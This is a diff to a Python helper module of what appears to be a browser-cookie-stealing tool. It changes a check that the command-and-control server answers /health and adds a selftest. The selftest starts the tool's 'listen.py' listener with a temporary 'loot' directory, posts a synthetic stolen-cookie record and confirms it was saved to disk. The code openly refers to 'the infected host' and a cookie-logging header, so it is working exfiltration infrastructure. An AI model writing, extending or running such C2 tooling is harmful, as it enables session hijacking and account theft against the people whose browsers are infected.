@@ -3,9 +3,18 @@
 Extracted from auto.py to keep the orchestrator thin. All public names are
 re-exported by auto.py so existing imports and tests keep working.
 """
+import json
+import os
+import shutil
 import socket
+import subprocess
+import sys
+import tempfile
+import time
 import urllib.parse
 import urllib.request
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 
 
 def detect_ip():
@@ -81,20 +90,110 @@ def find_best_port(start=9400, end=9500, preferred=None):
 
 
 def check_c2_reachable(c2_url, timeout=4):
-    """Best-effort TCP connect to the C2 host:port."""
+    """Verify the C2 serves /health, not merely that a port accepts TCP.
+
+    A local or LAN address is our own listen.py, so probe loopback: a TCP
+    connect to the LAN IP can fail from the same host (NAT hairpin) even while
+    the listener is healthy. A remote URL is probed over its real scheme, which
+    is the path the infected host will take. Returns (ok, detail).
+    """
     try:
         u = urllib.parse.urlparse(c2_url)
         host = u.hostname
         port = u.port or (443 if u.scheme == "https" else 80)
-        if host in ("127.0.0.1", "localhost"):
-            return True, "local"
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.settimeout(timeout)
-        s.connect((host, port))
-        s.close()
-        return True, "reachable"
+        if not host:
+            return False, "no hostname in C2 URL"
+        local = host.lower() in ("127.0.0.1", "localhost") or host == detect_ip()
+        if local:
+            try:
+                req = urllib.request.Request("http://127.0.0.1:%d/health" % port)
+                with urllib.request.urlopen(req, timeout=timeout) as resp:
+                    if resp.status == 200:
+                        return True, "local listener answers /health on %d" % port
+                    return False, "/health returned HTTP %d" % resp.status
+            except Exception:
+                return False, "listener not started on port %d" % port
+        target = "%s://%s%s/health" % (u.scheme or "http", u.netloc, u.path.rstrip("/"))
+        req = urllib.request.Request(target)
+        with urllib.request.urlopen(req, timeout=timeout) as resp:
+            if resp.status == 200:
+                return True, "%s answers /health" % host
+            return False, "/health returned HTTP %d" % resp.status
     except Exception as ex:
         return False, str(ex)
+
+
+def selftest_c2(port=None, timeout=8):
+    """Prove the C2 pipeline end-to-end with a throwaway listener.
+
+    Spawns listen.py on a free loopback port with a temporary loot dir, waits
+    for /health, POSTs one synthetic cookie and checks it reached disk.
+    Returns (ok, detail). Never touches the real loot directory.
+    """
+    if port is None:
+        port = find_best_port(9411, 9450)
+    if port is None:
+        return False, "no free port in 9411-9450 for the selftest"
+
+    work = tempfile.mkdtemp(prefix="ck_selftest_")
+    log_path = os.path.join(work, "listener.log")
+    log = open(log_path, "wb")
+    proc = subprocess.Popen(
+        [sys.executable, os.path.join(ROOT, "listen.py"), str(port),
+         "--bind", "127.0.0.1", "--loot", work],
+        stdout=log, stderr=subprocess.STDOUT, cwd=ROOT)
+    base = "http://127.0.0.1:%d" % port
+    ok, detail = False, ""
+    try:
+        deadline = time.time() + timeout
+        while time.time() < deadline and proc.poll() is None:
+            try:
+                with urllib.request.urlopen(base + "/health", timeout=1) as r:
+                    if r.status == 200:
+                        break
+            except Exception:
+                time.sleep(0.15)
+        else:
+            detail = "listener did not answer /health"
+
+        if not detail:
+            body = json.dumps([{
+                "browser": "selftest", "profile": "default",
+                "domain": "selftest.invalid", "name": "ck_selftest",
+                "value": "ok", "path": "/", "expirationDate": 0,
+            }]).encode("utf-8")
+            req = urllib.request.Request(
+                base + "/", data=body, method="POST",
+                headers={"Content-Type": "application/json",
+                         "X-CookieLog-Host": "selftest"})
+            with urllib.request.urlopen(req, timeout=4) as r:
+                if r.status != 200:
+                    detail = "POST returned HTTP %d" % r.status
+            if not detail:
+                rows = json.load(open(os.path.join(work, "all_cookies.json"), encoding="utf-8"))
+                if any(c.get("name") == "ck_selftest" for c in rows):
+                    ok, detail = True, "POST persisted 1 synthetic cookie"
+                else:
+                    detail = "POST accepted but no cookie on disk"
+    except Exception as ex:
+        detail = str(ex)
+    finally:
+        try:
+            proc.terminate()
+            proc.wait(timeout=5)
+        except Exception:
+            proc.kill()
+        log.close()
+        if not ok:
+            try:
+                with open(log_path, encoding="utf-8", errors="replace") as f:
+                    tail = " | ".join(f.read().splitlines()[-3:])
+                if tail:
+                    detail = (detail + " -- " if detail else "") + tail
+            except Exception:
+                pass
+        shutil.rmtree(work, ignore_errors=True)
+    return ok, detail
 
 
 def find_port_owner_pid(port):
